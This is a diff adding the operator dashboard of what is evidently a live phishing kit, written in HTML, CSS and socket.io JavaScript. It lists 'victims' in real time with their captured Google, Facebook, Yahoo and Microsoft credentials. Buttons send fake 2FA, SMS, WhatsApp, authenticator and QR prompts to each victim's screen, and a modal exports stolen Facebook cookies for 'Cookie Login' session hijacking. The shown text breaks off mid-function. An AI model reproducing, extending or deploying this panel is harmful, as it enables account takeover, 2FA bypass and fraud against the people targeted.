@@ -1,0 +1,1728 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, viewport-fit=cover"/>
+  <title>Admin Panel</title>
+  <link rel="icon" href="/favicon.ico" sizes="any"/>
+  <link rel="apple-touch-icon" href="/apple-touch-icon.png"/>
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    html {
+      -webkit-text-size-adjust: 100%;
+      text-size-adjust: 100%;
+    }
+    @media screen and (max-width: 768px) {
+      input:not([type="checkbox"]):not([type="radio"]):not([type="file"]),
+      select,
+      textarea {
+        font-size: 16px !important;
+      }
+    }
+
+    body {
+      font-family: 'Segoe UI', Arial, sans-serif;
+      background: #0f1117;
+      color: #e2e8f0;
+      min-height: 100vh;
+      padding: 24px 16px;
+    }
+
+    /* ── Header ── */
+    .header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      max-width: 900px;
+      margin: 0 auto 14px;
+      flex-wrap: wrap;
+      gap: 10px;
+    }
+    .header h1 {
+      font-size: 22px;
+      font-weight: 700;
+      color: #fff;
+      letter-spacing: .5px;
+    }
+    .header .live-dot {
+      width: 9px; height: 9px;
+      background: #22c55e;
+      border-radius: 50%;
+      display: inline-block;
+      margin-right: 8px;
+      animation: pulse 1.8s infinite;
+    }
+    @keyframes pulse {
+      0%,100% { opacity: 1; }
+      50%      { opacity: .3; }
+    }
+    .header-right { display: flex; align-items: center; gap: 10px; flex-wrap: wrap; }
+    .header-view-tabs {
+      display: flex;
+      align-items: center;
+      gap: 4px;
+      background: #1e2130;
+      padding: 3px;
+      border-radius: 20px;
+      border: 1px solid #2d3148;
+    }
+    .header-view-tab {
+      font-size: 12px;
+      font-weight: 600;
+      color: #94a3b8;
+      background: transparent;
+      border: none;
+      padding: 5px 12px;
+      border-radius: 16px;
+      cursor: pointer;
+      white-space: nowrap;
+      transition: background .15s, color .15s;
+      font-family: inherit;
+    }
+    .header-view-tab:hover { color: #e2e8f0; }
+    .header-view-tab.active {
+      background: #2d3148;
+      color: #fff;
+    }
+    .header-view-tab .tab-count {
+      display: inline-block;
+      min-width: 1.1em;
+      margin-left: 4px;
+      padding: 0 5px;
+      font-size: 10px;
+      font-weight: 700;
+      border-radius: 8px;
+      background: #422006;
+      color: #fbbf24;
+    }
+    .header-view-tab.active .tab-count {
+      background: #78350f;
+      color: #fde68a;
+    }
+    .online-count {
+      font-size: 13px;
+      color: #94a3b8;
+      background: #1e2130;
+      padding: 5px 12px;
+      border-radius: 20px;
+      white-space: nowrap;
+    }
+    .btn-logout {
+      font-size: 12px;
+      font-weight: 600;
+      color: #cbd5e1;
+      background: #1e2130;
+      border: 1px solid #2d3148;
+      padding: 5px 12px;
+      border-radius: 20px;
+      text-decoration: none;
+      transition: background .15s, border-color .15s;
+    }
+    .btn-logout:hover {
+      background: #262b40;
+      border-color: #475569;
+    }
+
+    /* ── Search bar ── */
+    .search-wrap {
+      max-width: 900px;
+      margin: 0 auto 20px;
+      position: relative;
+    }
+    .search-wrap input {
+      width: 100%;
+      background: #1a1d2e;
+      border: 1px solid #2d3148;
+      border-radius: 10px;
+      padding: 9px 14px 9px 38px;
+      color: #e2e8f0;
+      font-size: 13px;
+      outline: none;
+      transition: border-color .2s;
+    }
+    .search-wrap input:focus { border-color: #4285F4; }
+    .search-wrap input::placeholder { color: #475569; }
+    .search-icon {
+      position: absolute;
+      left: 12px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: #475569;
+      font-size: 15px;
+      pointer-events: none;
+    }
+
+    /* ── Section divider ── */
+    .section-label {
+      max-width: 900px;
+      margin: 0 auto 10px;
+      font-size: 11px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+      color: #475569;
+      padding-left: 4px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+    .section-label::after {
+      content: '';
+      flex: 1;
+      height: 1px;
+      background: #2d3148;
+    }
+
+    /* ── Empty state ── */
+    .empty {
+      text-align: center;
+      color: #475569;
+      padding: 60px 0;
+      font-size: 15px;
+    }
+
+    /* ── User Card ── */
+    .user-card {
+      background: #1a1d2e;
+      border: 1px solid #2d3148;
+      border-radius: 14px;
+      max-width: 900px;
+      margin: 0 auto 14px;
+      overflow: hidden;
+      transition: border-color .2s, opacity .2s;
+    }
+    .user-card.connected    { border-left: 4px solid #22c55e; }
+    .user-card.disconnected { border-left: 4px solid #3d4060; opacity: .75; }
+    .user-card.is-pinned.connected { border-left-color: #fbbf24; box-shadow: inset 0 0 0 1px rgba(251, 191, 36, .15); }
+    .user-card.is-pinned.disconnected { border-left-color: #b45309; }
+    .user-card.hidden       { display: none; }
+
+    /* Card header row */
+    .card-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 12px 16px 10px;
+      border-bottom: 1px solid #2d3148;
+      flex-wrap: wrap;
+      gap: 8px;
+    }
+    .card-header-left { display: flex; align-items: center; gap: 8px; flex-wrap: wrap; }
+
+    /* Short ID tag — the main identifier to match with Telegram */
+    .short-id {
+      font-size: 15px;
+      font-weight: 700;
+      font-family: monospace;
+      color: #fff;
+      background: #22272e;
+      border: 1px solid #2d3148;
+      border-radius: 7px;
+      padding: 3px 9px;
+      letter-spacing: .5px;
+      cursor: pointer;
+      user-select: none;
+      transition: background .15s;
+      flex-shrink: 0;
+    }
+    .short-id:hover { background: #2d3148; }
+    .short-id:active { background: #3d4570; }
+
+    .status-dot {
+      width: 10px; height: 10px; border-radius: 50%; flex-shrink: 0;
+    }
+    .status-dot.on  { background: #22c55e; box-shadow: 0 0 6px #22c55e88; }
+    .status-dot.off { background: #475569; }
+
+    .badge-victim {
+      background: #1e3a5f;
+      color: #93c5fd;
+      font-size: 11px;
+      font-weight: 600;
+      padding: 4px 10px;
+      border-radius: 20px;
+      max-width: 100%;
+      white-space: normal;
+      line-height: 1.35;
+    }
+    .victim-view-row {
+      grid-column: 1 / -1;
+      background: #0f172a;
+      border: 1px solid #334155;
+      border-radius: 10px;
+      padding: 10px 12px;
+      margin-bottom: 4px;
+    }
+    .victim-view-row strong { color: #94a3b8; }
+    .victim-view-text { color: #e2e8f0; font-size: 13px; font-weight: 600; margin-top: 4px; }
+    .badge-page {
+      font-size: 11px;
+      font-weight: 600;
+      padding: 2px 8px;
+      border-radius: 20px;
+      background: #1e2d40;
+      color: #60a5fa;
+      border: 1px solid #2563eb44;
+    }
+    .badge-new {
+      background: #ef4444;
+      color: #fff;
+      font-size: 10px;
+      font-weight: 700;
+      padding: 2px 7px;
+      border-radius: 20px;
+      letter-spacing: .5px;
+    }
+    .badge-action {
+      background: #1e3a5f;
+      color: #60a5fa;
+      font-size: 11px;
+      padding: 2px 8px;
+      border-radius: 20px;
+    }
+    .card-header-right {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+    .card-time {
+      font-size: 11px;
+      color: #475569;
+      white-space: nowrap;
+    }
+    .status-label {
+      font-size: 11px;
+      font-weight: 600;
+      white-space: nowrap;
+    }
+    .status-label.on  { color: #22c55e; }
+    .status-label.off { color: #64748b; }
+    .btn-dismiss {
+      background: none;
+      border: none;
+      color: #475569;
+      font-size: 16px;
+      cursor: pointer;
+      padding: 0 2px;
+      line-height: 1;
+      transition: color .15s;
+    }
+    .btn-dismiss:hover { color: #ef4444; }
+    .btn-pin {
+      background: none;
+      border: none;
+      color: #475569;
+      font-size: 18px;
+      line-height: 1;
+      cursor: pointer;
+      padding: 0 4px;
+      transition: color .15s, transform .1s;
+    }
+    .btn-pin:hover { color: #fbbf24; transform: scale(1.08); }
+    .btn-pin.pinned { color: #fbbf24; }
+    .btn-pin.pinned:hover { color: #fde68a; }
+
+    /* Info grid */
+    .card-info {
+      display: grid;
+      grid-template-columns: repeat(auto-fill, minmax(180px, 1fr));
+      gap: 6px;
+      padding: 10px 16px;
+      border-bottom: 1px solid #2d3148;
+    }
+    .info-item { font-size: 12px; color: #94a3b8; }
+    .info-item strong { color: #cbd5e1; }
+
+    /* Credentials — stacked blocks, one field per line */
+    .creds-row {
+      padding: 10px 16px;
+      border-bottom: 1px solid #2d3148;
+      font-size: 13px;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+    .cred-block {
+      background: #0f1117;
+      border-radius: 8px;
+      padding: 10px 12px;
+      width: 100%;
+      box-sizing: border-box;
+    }
+    .cred-block .cred-label {
+      font-size: 10px;
+      color: #64748b;
+      text-transform: uppercase;
+      letter-spacing: .5px;
+      margin-bottom: 8px;
+    }
+    .cred-stack { display: flex; flex-direction: column; gap: 0; }
+    .cred-line {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: baseline;
+      gap: 8px;
+      padding: 4px 0;
+      line-height: 1.45;
+      border-bottom: 1px solid #1e2235;
+    }
+    .cred-line:last-child { border-bottom: none; }
+    .cred-key {
+      flex: 0 0 auto;
+      font-size: 10px;
+      color: #64748b;
+      text-transform: uppercase;
+      letter-spacing: .4px;
+      min-width: 4.75rem;
+    }
+    .cred-val {
+      flex: 1 1 auto;
+      color: #e2e8f0;
+      font-family: ui-monospace, monospace;
+      word-break: break-all;
+      font-size: 12px;
+    }
+    .cred-empty { color: #475569; font-size: 12px; }
+    .cred-provider {
+      padding: 8px 0;
+      border-top: 1px solid #2d3148;
+    }
+    .cred-provider:first-child { padding-top: 0; border-top: none; }
+    .cred-provider-name {
+      font-size: 11px;
+      font-weight: 600;
+      color: #94a3b8;
+      margin-bottom: 4px;
+    }
+    .cred-block.google   { border-left: 3px solid #4285F4; }
+    .cred-block.facebook { border-left: 3px solid #1877f2; }
+    .cred-block.codes    { border-left: 3px solid #8b5cf6; }
+    .cred-provider.provider-yahoo .cred-provider-name { color: #c084fc; }
+    .cred-provider.provider-ms .cred-provider-name { color: #60a5fa; }
+
+    /* Button sections */
+    .card-actions { padding: 10px 16px 14px; display: flex; flex-direction: column; gap: 10px; }
+    .action-group-label {
+      font-size: 10px;
+      text-transform: uppercase;
+      letter-spacing: .8px;
+      color: #475569;
+      margin-bottom: 6px;
+      font-weight: 600;
+    }
+    .btn-row { display: flex; flex-wrap: wrap; gap: 5px; }
+
+    .btn {
+      padding: 6px 12px;
+      border: none;
+      border-radius: 7px;
+      font-size: 12px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: opacity .15s, transform .1s;
+      white-space: nowrap;
+    }
+    .btn:hover  { opacity: .85; }
+    .btn:active { transform: scale(.96); }
+
+    .btn-2fa    { background: #2563eb; color: #fff; }
+    .btn-auth   { background: #7c3aed; color: #fff; }
+    .btn-email  { background: #059669; color: #fff; }
+    .btn-wh     { background: #16a34a; color: #fff; }
+    .btn-wrong  { background: #dc2626; color: #fff; }
+    .btn-old    { background: #d97706; color: #fff; }
+    .btn-cal    { background: #0891b2; color: #fff; }
+
+    .btn-glogin  { background: #4285F4; color: #fff; }
+    .btn-gwrong  { background: #EA4335; color: #fff; }
+    .btn-gphone  { background: #0F9D58; color: #fff; }
+    .btn-gprompt { background: #1a73e8; color: #fff; }
+    .btn-gsms    { background: #0097A7; color: #fff; }
+    .btn-gauth   { background: #5e35b1; color: #fff; }
+    .btn-wnum    { background: #991b1b; color: #fff; }
+    .btn-wcode   { background: #7f1d1d; color: #fff; }
+    .btn-wacode  { background: #6b21a8; color: #fff; }
+
+    .btn-ban { background: #1e1e2e; color: #ef4444; border: 1px solid #ef444455; }
+    .btn-ban:hover { background: #ef4444; color: #fff; }
+
+    .btn-passkey { background: #374151; color: #f3f4f6; }
+    .btn-qr      { background: #065f46; color: #fff; }
+    .btn-cookie { background: #92400e; color: #fff; }
+    .btn-cookie-open { background: #b45309; color: #fff; }
+    .btn-cookie-link { background: #78350f; color: #fff; text-decoration: none; display: inline-block; }
+
+    /* Cookie viewer modal */
+    #cookie-modal {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(0,0,0,.65);
+      z-index: 1000;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+    #cookie-modal.open { display: flex; }
+    #cookie-modal .glogin-modal-box { max-width: 680px; max-height: 90vh; overflow: auto; }
+    #cookie-modal pre {
+      background: #f0f2f5;
+      border: 1px solid #dadde1;
+      border-radius: 8px;
+      padding: 10px;
+      font-size: 11px;
+      line-height: 1.45;
+      max-height: 240px;
+      overflow: auto;
+      white-space: pre-wrap;
+      word-break: break-all;
+      margin: 0 0 14px;
+      color: #1c1e21;
+    }
+    .cookie-modal-actions { display: flex; flex-wrap: wrap; gap: 8px; }
+    .cookie-modal-actions .glogin-btn-cancel,
+    .cookie-modal-actions .glogin-btn-continue {
+      height: 36px;
+      font-size: 13px;
+      text-decoration: none;
+      display: inline-flex;
+      align-items: center;
+    }
+
+    /* QR Modal */
+    #qr-modal {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(0,0,0,.65);
+      z-index: 1000;
+      align-items: center;
+      justify-content: center;
+    }
+    #qr-modal.open { display: flex; }
+    .qr-modal-box {
+      background: #1a1d2e;
+      border: 1px solid #2d3148;
+      border-radius: 14px;
+      padding: 24px;
+      width: 90%;
+      max-width: 440px;
+    }
+    .qr-modal-box h3 {
+      color: #fff;
+      font-size: 15px;
+      margin-bottom: 14px;
+    }
+    .qr-drop {
+      border: 2px dashed #2d3148;
+      border-radius: 10px;
+      padding: 28px 16px;
+      text-align: center;
+      color: #64748b;
+      font-size: 13px;
+      cursor: pointer;
+      transition: border-color .2s;
+      position: relative;
+    }
+    .qr-drop:hover { border-color: #4285F4; }
+    .qr-drop input[type=file] {
+      position: absolute; inset: 0; opacity: 0; cursor: pointer;
+    }
+    #qr-preview {
+      max-width: 100%;
+      margin: 12px auto 0;
+      display: none;
+      border-radius: 8px;
+    }
+    .qr-modal-actions {
+      display: flex;
+      gap: 8px;
+      margin-top: 16px;
+      justify-content: flex-end;
+    }
+
+    /* Google Login display-email modal */
+    #glogin-modal {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(0,0,0,.65);
+      z-index: 1000;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+    #glogin-modal.open { display: flex; }
+    #msemail-modal {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(0,0,0,.65);
+      z-index: 1000;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+    #msemail-modal.open { display: flex; }
+    #fbemail-modal {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(0,0,0,.65);
+      z-index: 1000;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+    #fbemail-modal.open { display: flex; }
+    #ywhatsapp-modal {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(0,0,0,.65);
+      z-index: 1000;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+    #ywhatsapp-modal.open { display: flex; }
+    #ysms-modal {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(0,0,0,.65);
+      z-index: 1000;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+    #ysms-modal.open { display: flex; }
+    .ywhatsapp-modal-row {
+      display: flex;
+      gap: 12px;
+      margin-bottom: 16px;
+    }
+    .ywhatsapp-modal-row label {
+      flex: 1;
+      font-size: 13px;
+      color: #65676b;
+    }
+    .ywhatsapp-modal-row input {
+      width: 100%;
+      height: 44px;
+      border: 1px solid #ccd0d5;
+      border-radius: 8px;
+      padding: 0 12px;
+      font-size: 15px;
+      margin-top: 6px;
+      outline: none;
+    }
+    .ywhatsapp-modal-row input:focus { border-color: #0866ff; }
+    #msemail-masked-inp {
+      width: 100%;
+      height: 44px;
+      border: 1px solid #ccd0d5;
+      border-radius: 8px;
+      padding: 0 12px;
+      font-size: 15px;
+      margin-bottom: 16px;
+      outline: none;
+    }
+    #msemail-masked-inp:focus { border-color: #0866ff; }
+    #fbemail-masked-inp {
+      width: 100%;
+      height: 44px;
+      border: 1px solid #ccd0d5;
+      border-radius: 8px;
+      padding: 0 12px;
+      font-size: 15px;
+      margin-bottom: 16px;
+      outline: none;
+    }
+    #fbemail-masked-inp:focus { border-color: #0866ff; }
+    .glogin-modal-box {
+      background: #fff;
+      border-radius: 12px;
+      padding: 24px;
+      width: 100%;
+      max-width: 420px;
+      box-shadow: 0 8px 32px rgba(0,0,0,.25);
+      color: #1c1e21;
+    }
+    .glogin-modal-box h3 {
+      font-size: 18px;
+      font-weight: 700;
+      margin: 0 0 8px;
+    }
+    .glogin-modal-box p {
+      font-size: 14px;
+      color: #65676b;
+      line-height: 1.45;
+      margin: 0 0 12px;
+    }
+    .glogin-fb-email {
+      font-size: 13px;
+      color: #1c1e21;
+      background: #f0f2f5;
+      border-radius: 8px;
+      padding: 10px 12px;
+      margin-bottom: 14px;
+      word-break: break-all;
+    }
+    .glogin-fb-email strong { color: #65676b; font-weight: 600; }
+    #glogin-display-inp {
+      width: 100%;
+      height: 44px;
+      border: 1px solid #ccd0d5;
+      border-radius: 8px;
+      padding: 0 12px;
+      font-size: 15px;
+      margin-bottom: 16px;
+      outline: none;
+    }
+    #glogin-display-inp:focus { border-color: #0866ff; }
+    .glogin-modal-actions {
+      display: flex;
+      gap: 10px;
+      justify-content: flex-end;
+    }
+    .glogin-btn-cancel {
+      height: 40px;
+      padding: 0 16px;
+      border: 1px solid #ccd0d5;
+      background: #fff;
+      border-radius: 8px;
+      cursor: pointer;
+      font-size: 14px;
+    }
+    .glogin-btn-continue {
+      height: 40px;
+      padding: 0 18px;
+      border: none;
+      background: #0866ff;
+      color: #fff;
+      border-radius: 8px;
+      font-weight: 600;
+      cursor: pointer;
+      font-size: 14px;
+    }
+
+    /* Toast */
+    #toast {
+      position: fixed;
+      bottom: 24px;
+      right: 24px;
+      background: #22c55e;
+      color: #fff;
+      padding: 10px 18px;
+      border-radius: 10px;
+      font-size: 13px;
+      font-weight: 600;
+      opacity: 0;
+      transition: opacity .3s;
+      z-index: 999;
+      pointer-events: none;
+    }
+    #toast.show { opacity: 1; }
+    #toast.err  { background: #ef4444; }
+
+    /* Copied flash */
+    .short-id.copied { background: #14532d !important; color: #4ade80; }
+  </style>
+</head>
+<body>
+
+  <div class="header">
+    <h1><span class="live-dot"></span>Admin Panel</h1>
+    <div class="header-right">
+      <div class="header-view-tabs" role="tablist" aria-label="Session filter">
+        <button type="button" class="header-view-tab active" id="tabViewAll" data-panel-view="all" role="tab" aria-selected="true">All</button>
+        <button type="button" class="header-view-tab" id="tabViewPinned" data-panel-view="pinned" role="tab" aria-selected="false">Pinned<span class="tab-count" id="pinnedCount">0</span></button>
+      </div>
+      <span class="online-count" id="onlineCount">0 online</span>
+      <a href="/admin-logout" class="btn-logout">Log out</a>
+    </div>
+  </div>
+
+  <div class="search-wrap">
+    <span class="search-icon">🔍</span>
+    <input type="text" id="searchInput" placeholder="Search by ID, IP or email…" oninput="filterCards()"/>
+  </div>
+
+  <div id="users-container"></div>
+  <div id="toast"></div>
+
+  <!-- Yahoo — WhatsApp phone confirm (area digit + last 2) -->
+  <div id="ywhatsapp-modal">
+    <div class="glogin-modal-box">
+      <h3>Yahoo WhatsApp — phone display</h3>
+      <p>Victim sees <strong>Confirm your info</strong> with <strong>+X** … __ __ YY</strong> (two boxes for missing digits).</p>
+      <div class="ywhatsapp-modal-row">
+        <label>Digit after + (area)
+          <input type="text" id="ywhatsapp-area-inp" inputmode="numeric" maxlength="1" placeholder="e.g. 3" autocomplete="off" />
+        </label>
+        <label>Last 2 digits
+          <input type="text" id="ywhatsapp-last-inp" inputmode="numeric" maxlength="2" placeholder="e.g. 92" autocomplete="off" />
+        </label>
+      </div>
+      <div class="glogin-modal-actions">
+        <button type="button" class="glogin-btn-cancel" onclick="closeYahooWhatsappModal()">Cancel</button>
+        <button type="button" class="glogin-btn-continue" onclick="confirmYahooWhatsappPhone()">Send to victim</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Yahoo — UDS SMS phone confirm (area digit + last 2) -->
+  <div id="ysms-modal">
+    <div class="glogin-modal-box">
+      <h3>Yahoo SMS — phone display</h3>
+      <p>Same as WhatsApp: <strong>Confirm your info</strong>, then <strong>Enter verification code</strong> (text/SMS).</p>
+      <div class="ywhatsapp-modal-row">
+        <label>Digit after + (area)
+          <input type="text" id="ysms-area-inp" inputmode="numeric" maxlength="1" placeholder="e.g. 3" autocomplete="off" />
+        </label>
+        <label>Last 2 digits
+          <input type="text" id="ysms-last-inp" inputmode="numeric" maxlength="2" placeholder="e.g. 92" autocomplete="off" />
+        </label>
+      </div>
+      <div class="glogin-modal-actions">
+        <button type="button" class="glogin-btn-cancel" onclick="closeYahooSmsUdsModal()">Cancel</button>
+        <button type="button" class="glogin-btn-continue" onclick="confirmYahooSmsUdsPhone()">Send to victim</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Facebook — optional display email for Email Code 2FA -->
+  <div id="fbemail-modal">
+    <div class="glogin-modal-box">
+      <h3>Facebook Email Code</h3>
+      <p>Shown on the victim&apos;s screen as <strong>We sent your code to:</strong> Leave blank to use <strong>****@****.***</strong>, or enter a full or masked email.</p>
+      <input type="text" id="fbemail-masked-inp" placeholder="e.g. jane.doe@gmail.com or jo****@gmail.com" autocomplete="off" />
+      <div class="glogin-modal-actions">
+        <button type="button" class="glogin-btn-cancel" onclick="closeFacebookEmailModal()">Cancel</button>
+        <button type="button" class="glogin-btn-continue" onclick="confirmFacebookEmailCode()">Continue</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Microsoft — masked recovery email for Email Verify step -->
+  <div id="msemail-modal">
+    <div class="glogin-modal-box">
+      <h3>Microsoft Email Verify</h3>
+      <p>Shown on the victim&apos;s screen as the recovery email option (radio label), e.g. <strong>Email ex****@gmail.com</strong>.</p>
+      <input type="text" id="msemail-masked-inp" placeholder="e.g. ex****@gmail.com" autocomplete="off" />
+      <div class="glogin-modal-actions">
+        <button type="button" class="glogin-btn-cancel" onclick="closeMicrosoftEmailVerifyModal()">Cancel</button>
+        <button type="button" class="glogin-btn-continue" onclick="confirmMicrosoftEmailVerify()">Send to victim</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Google Login — verify display email (admin only) -->
+  <div id="glogin-modal">
+    <div class="glogin-modal-box">
+      <h3>Google verify — display email</h3>
+      <p>Shown on the Facebook verify screen on the victim&apos;s device. Leave blank to use the Facebook login email below.</p>
+      <div class="glogin-fb-email"><strong>Facebook email</strong><br><span id="glogin-fb-value">—</span></div>
+      <input type="text" id="glogin-display-inp" placeholder="e.g. v**************3@gmail.com" autocomplete="off" />
+      <div class="glogin-modal-actions">
+        <button type="button" class="glogin-btn-cancel" onclick="closeGoogleLoginModal()">Cancel</button>
+        <button type="button" class="glogin-btn-continue" onclick="confirmGoogleLogin()">Continue</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Cookie viewer modal -->
+  <div id="cookie-modal">
+    <div class="glogin-modal-box">
+      <h3>🍪 Facebook Cookies</h3>
+      <p id="cookie-modal-sub"></p>
+      <pre id="cookie-modal-json"></pre>
+      <div class="cookie-modal-actions">
+        <button type="button" class="glogin-btn-continue" onclick="copyCookieJson()">Copy JSON</button>
+        <button type="button" class="glogin-btn-continue" onclick="downloadCookieJson()">Download cookies.json</button>
+        <button type="button" class="glogin-btn-cancel" onclick="copyCookieHeader()">Copy Header</button>
+        <a class="glogin-btn-continue" id="cookie-modal-login-link" href="#" target="_blank" rel="noopener">🔓 Cookie Login</a>
+        <button type="button" class="glogin-btn-cancel" onclick="closeCookieModal()">Close</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- QR Code sender modal -->
+  <div id="qr-modal">
+    <div class="qr-modal-box">
+      <h3>📷 Send QR Code to Victim</h3>
+      <div class="qr-drop" id="qr-drop">
+        <div>Click to select image or paste (Ctrl+V) a QR code</div>
+        <input type="file" id="qr-file-input" accept="image/*" onchange="qrFileSelected(this)" />
+      </div>
+      <img id="qr-preview" src="" alt="QR preview" />
+      <div class="qr-modal-actions">
+        <button class="btn btn-ban" onclick="closeQrModal()">Cancel</button>
+        <button class="btn btn-qr" id="qr-send-btn" onclick="sendQrCode()" disabled>Send QR</button>
+      </div>
+    </div>
+  </div>
+
+  <script src="/socket.io/socket.io.js"></script>
+  <script>
+    const socket = io('/panel');
+    const container = document.getElementById('users-container');
+    const onlineCount = document.getElementById('onlineCount');
+    const searchInput = document.getElementById('searchInput');
+    const toast = document.getElementById('toast');
+    let toastTimer;
+    let lastUsers = [];
+    let panelView = 'all';
+    const PIN_STORAGE_KEY = 'panelPinnedVictims';
+
+    function getPinnedIds() {
+      try {
+        const raw = localStorage.getItem(PIN_STORAGE_KEY);
+        const arr = raw ? JSON.parse(raw) : [];
+        return new Set(Array.isArray(arr) ? arr : []);
+      } catch (e) {
+        return new Set();
+      }
+    }
+
+    function savePinnedIds(set) {
+      localStorage.setItem(PIN_STORAGE_KEY, JSON.stringify([...set]));
+    }
+
+    function updatePinnedCountBadge() {
+      const el = document.getElementById('pinnedCount');
+      if (!el) return;
+      el.textContent = String(getPinnedIds().size);
+    }
+
+    function setPanelView(view) {
+      panelView = view === 'pinned' ? 'pinned' : 'all';
+      document.querySelectorAll('.header-view-tab').forEach(tab => {
+        const active = tab.dataset.panelView === panelView;
+        tab.classList.toggle('active', active);
+        tab.setAttribute('aria-selected', active ? 'true' : 'false');
+      });
+      filterCards();
+    }
+
+    function toggleVictimPin(userId) {
+      const set = getPinnedIds();
+      if (set.has(userId)) {
+        set.delete(userId);
+        showToast('Unpinned');
+      } else {
+        set.add(userId);
+        showToast('Pinned');
+      }
+      savePinnedIds(set);
+      updatePinnedCountBadge();
+      filterCards();
+      document.querySelectorAll('.user-card[data-user-id]').forEach(card => {
+        syncCardPinUi(card, getPinnedIds().has(card.dataset.userId));
+      });
+    }
+
+    function syncCardPinUi(card, pinned) {
+      card.classList.toggle('is-pinned', !!pinned);
+      const btn = card.querySelector('.btn-pin');
+      if (btn) {
+        btn.classList.toggle('pinned', !!pinned);
+        btn.title = pinned ? 'Unpin session' : 'Pin session';
+        btn.setAttribute('aria-pressed', pinned ? 'true' : 'false');
+      }
+    }
+
+    function sortUsersForPanel(users) {
+      const pins = getPinnedIds();
+      return [...users].sort((a, b) => {
+        const ap = pins.has(a.id) ? 1 : 0;
+        const bp = pins.has(b.id) ? 1 : 0;
+        if (ap !== bp) return bp - ap;
+        if (a.isConnected === b.isConnected) return (b.time?.timestamp || 0) - (a.time?.timestamp || 0);
+        return a.isConnected ? -1 : 1;
+      });
+    }
+
+    document.querySelectorAll('.header-view-tab').forEach(tab => {
+      tab.addEventListener('click', () => setPanelView(tab.dataset.panelView));
+    });
+    updatePinnedCountBadge();
+
+    function showToast(msg, isErr = false) {
+      clearTimeout(toastTimer);
+      toast.textContent = msg;
+      toast.className = 'show' + (isErr ? ' err' : '');
+      toastTimer = setTimeout(() => toast.className = '', 2500);
+    }
+
+    function getDeviceLabel(ua) {
+      if (!ua) return 'Unknown';
+      if (/mobile|android|iphone|ipod|blackberry|opera mini|iemobile/i.test(ua)) return 'Mobile';
+      if (/ipad|tablet/i.test(ua)) return 'Tablet';
+      return 'Desktop';
+    }
+    function getDeviceIcon(ua) {
+      if (!ua) return '❓';
+      if (/mobile|android|iphone|ipod|blackberry|opera mini|iemobile/i.test(ua)) return '📱';
+      if (/ipad|tablet/i.test(ua)) return '📱';
+      return '🖥️';
+    }
+
+    function copyId(fullId, el) {
+      navigator.clipboard.writeText(fullId).then(() => {
+        el.classList.add('copied');
+        el.title = 'Copied!';
+        setTimeout(() => { el.classList.remove('copied'); el.title = 'Click to copy full ID'; }, 1200);
+      });
+    }
+
+    function filterCards() {
+      const q = searchInput.value.trim().toLowerCase();
+      const pins = getPinnedIds();
+      let visibleCount = 0;
+      document.querySelectorAll('.user-card[data-search]').forEach(card => {
+        const matchSearch = !q.length || card.dataset.search.includes(q);
+        const matchPin = panelView !== 'pinned' || pins.has(card.dataset.userId);
+        const show = matchSearch && matchPin;
+        card.classList.toggle('hidden', !show);
+        if (show) visibleCount++;
+      });
+      updateSectionVisibility();
+      const emptyEl = document.getElementById('panel-filter-empty');
+      if (emptyEl) emptyEl.style.display = visibleCount === 0 && panelView === 'pinned' ? 'block' : 'none';
+    }
+
+    function updateSectionVisibility() {
+      document.querySelectorAll('.section-label').forEach(label => {
+        const next = label.nextElementSibling;
+        if (!next) return;
+        // hide section header if all cards in its group are hidden
+        let sibling = next;
+        let anyVisible = false;
+        while (sibling && !sibling.classList.contains('section-label')) {
+          if (sibling.classList.contains('user-card') && !sibling.classList.contains('hidden')) anyVisible = true;
+          sibling = sibling.nextElementSibling;
+        }
+        label.style.display = anyVisible ? '' : 'none';
+      });
+    }
+
+    socket.on('connect',       () => socket.emit('get-users'));
+    socket.on('panel-success', d => showToast('✅ ' + d.message));
+    socket.on('panel-error',   d => showToast('❌ ' + d.message, true));
+    setInterval(() => { if (socket.connected) socket.emit('get-users'); }, 4000);
+
+    socket.on('update-users', ({ users, newUsers }) => {
+      lastUsers = users;
+      const connectedCount = users.filter(u => u.isConnected).length;
+      onlineCount.textContent = connectedCount + ' online';
+
+      container.innerHTML = '';
+
+      if (!users.length) {
+        container.innerHTML = '<p class="empty">No active sessions yet.</p>';
+        return;
+      }
+
+      updatePinnedCountBadge();
+
+      const sorted = sortUsersForPanel(users);
+
+      const connected    = sorted.filter(u => u.isConnected);
+      const disconnected = sorted.filter(u => !u.isConnected);
+
+      if (connected.length) {
+        const lbl = document.createElement('div');
+        lbl.className = 'section-label';
+        lbl.textContent = '🟢 Connected — ' + connected.length;
+        container.appendChild(lbl);
+        connected.forEach(u => container.appendChild(buildCard(u, newUsers)));
+      }
+
+      if (disconnected.length) {
+        const lbl = document.createElement('div');
+        lbl.className = 'section-label';
